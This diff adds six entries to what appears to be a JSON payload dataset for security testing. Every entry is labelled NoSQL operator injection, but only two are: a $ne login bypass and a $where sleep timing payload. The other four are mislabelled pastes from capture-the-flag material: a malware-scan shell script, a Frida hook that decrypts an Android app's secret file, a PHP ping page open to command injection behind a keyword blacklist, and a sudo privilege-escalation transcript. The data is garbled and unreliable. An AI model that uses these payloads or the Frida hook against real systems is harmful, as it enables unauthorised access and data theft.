@@ -78,5 +78,65 @@
     "encoding": "none",
     "expected_signal": "unicode-escaped operator key decoded by JSON parser but missed by WAF inspection",
     "verify": "compare escaped vs plain operator key responses"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "emily@pilgrimage:~$ cat /usr/sbin/malwarescan.sh\n#!/bin/bash\n\nblacklist=(\"Executable script\" \"Microsoft executable\")\n\n/usr/bin/inotifywait -m -e create /var/www/pilgrimage.htb/shrunk/ | while read FILE; do\n\tfilename=\"/var/www/pilgrimage.htb/shrunk/$(/usr/bin/echo \"$FILE\" | /usr/bin/tail -n 1 | /usr/bin/sed -n -e 's/^.*CREATE //p')\"\n\tbinout=\"$(/usr/local/bin/binwalk -e \"$filename\")\"\n        for banned in \"${blacklist[@]}\"; do\n\t\tif [[ \"$binout\" == *\"$banned\"* ]]; then\n\t\t\t/usr/bin/rm \"$filename\"\n\t\t\tbreak\n\t\tfi\n\tdone\ndone",
+    "encoding": "none",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Java.perform(function() {\n\n    Java.enumerateLoadedClasses({\n        onMatch: function(className) {\n            if (className === \"com.plcoding.androidcrypto.CryptoManager\") {\n                Java.choose(className, {\n                    onMatch: function(instance) {\n\n                        console.log(\"Found an instance of CryptoManager\");\n                        console.log(\"Creating FileInputStream with /data/data/com.plcoding.androidcrypto/files/secret.txt\");\n                        var File = Java.use(\"java.io.File\");\n                        var FileInputStream = Java.use(\"java.io.FileInputStream\");\n\n                        var filePath = \"/data/data/com.plcoding.androidcrypto/files/secret.txt\";\n                        var file = Java.cast(File.$new(filePath), File);\n                        var fileInputStream = FileInputStream.$new(file);\n\n                        console.log(\"Calling to decrypt...\");\n                        var flagByteArray = Java.array('byte', instance.decrypt(fileInputStream)); // Convert to Java byte array\n                        var str = String.fromCharCode.apply(null, flagByteArray);\n                        console.log(\"Flag: \" + str);\n                    },\n                    onComplete: function() {}\n                });\n            }\n        },\n        onComplete: function() {}\n    });\n\n});",
+    "encoding": "none",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "?php\n   if (isset($_POST['submitt']))\n{\n   \t$word=array(\";\",\"&&\",\"/\",\"bin\",\"&\",\" &&\",\"ls\",\"nc\",\"dir\",\"pwd\");\n   \t$pinged=$_POST['pinger'];\n   \t$newStr = str_replace($word, \"\", $pinged);\n   \tif(strcmp($pinged, $newStr) == 0)\n\t\t{\n\t\t    $flag=1;\n\t\t}\n       else\n\t\t{\n\t\t   $flag=0;\n\t\t}\n}\n\nif ($flag==1){\n$outer=shell_exec(\"ping -c 3 $pinged\");\necho \"<pre>$outer</pre>\";\n}\n?>\n\n\n</pre>",
+    "encoding": "none",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\"username\":{\"$ne\":\"invalid\"},\"password\":\"peter\"}",
+    "encoding": "json",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"username\": \"carlos\",\n  \"password\": { \"$ne\": \"invalid\" },\n  \"$where\": \"sleep(5000)\"\n}",
+    "encoding": "json",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "NoSQL operator injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "[guly@networked ~]$ sudo -l\nsudo -l\nMatching Defaults entries for guly on networked:\n    !visiblepw, always_set_home, match_group_by_gid, always_query_group_plugin, env_reset, env_keep=\"COLORS DISPLAY\n    HOSTNAME HISTSIZE KDEDIR LS_COLORS\", env_keep+=\"MAIL PS1 PS2 QTDIR USERNAME LANG LC_ADDRESS LC_CTYPE\",\n    env_keep+=\"LC_COLLATE LC_IDENTIFICATION LC_MEASUREMENT LC_MESSAGES\", env_keep+=\"LC_MONETARY LC_NAME LC_NUMERIC\n    LC_PAPER LC_TELEPHONE\", env_keep+=\"LC_TIME LC_ALL LANGUAGE LINGUAS _XKB_CHARSET XAUTHORITY\",\n    secure_path=/sbin\\:/bin\\:/usr/sbin\\:/usr/bin\n\nUser guly may run the following commands on networked:\n    (root) NOPASSWD: /usr/local/sbin/changename.sh\n[guly@networked ~]$ cat /usr/local/sbin/changename.sh\ncat /usr/local/sbin/changename.sh\n#!/bin/bash -p\ncat > /etc/sysconfig/network-scripts/ifcfg-guly << EoF\nDEVICE=guly0\nONBOOT=no\nNM_CONTROLLED=no\nEoF\n\nregexp=\"^[a-zA-Z0-9_\\ /-]+$\"\n\nfor var in NAME PROXY_METHOD BROWSER_ONLY BOOTPROTO; do\n        echo \"interface $var:\"\n        read x\n        while [[ ! $x =~ $regexp ]]; do\n                echo \"wrong input, try again\"\n                echo \"interface $var:\"\n                read x\n        done\n        echo $var=$x >> /etc/sysconfig/network-scripts/ifcfg-guly\ndone\n\n/sbin/ifup guly0",
+    "encoding": "json",
+    "expected_signal": "login bypass or records returned for injected expression",
+    "verify": "send operator variants or JS-string expressions in request body; compare result/auth differences"
   }
 ]
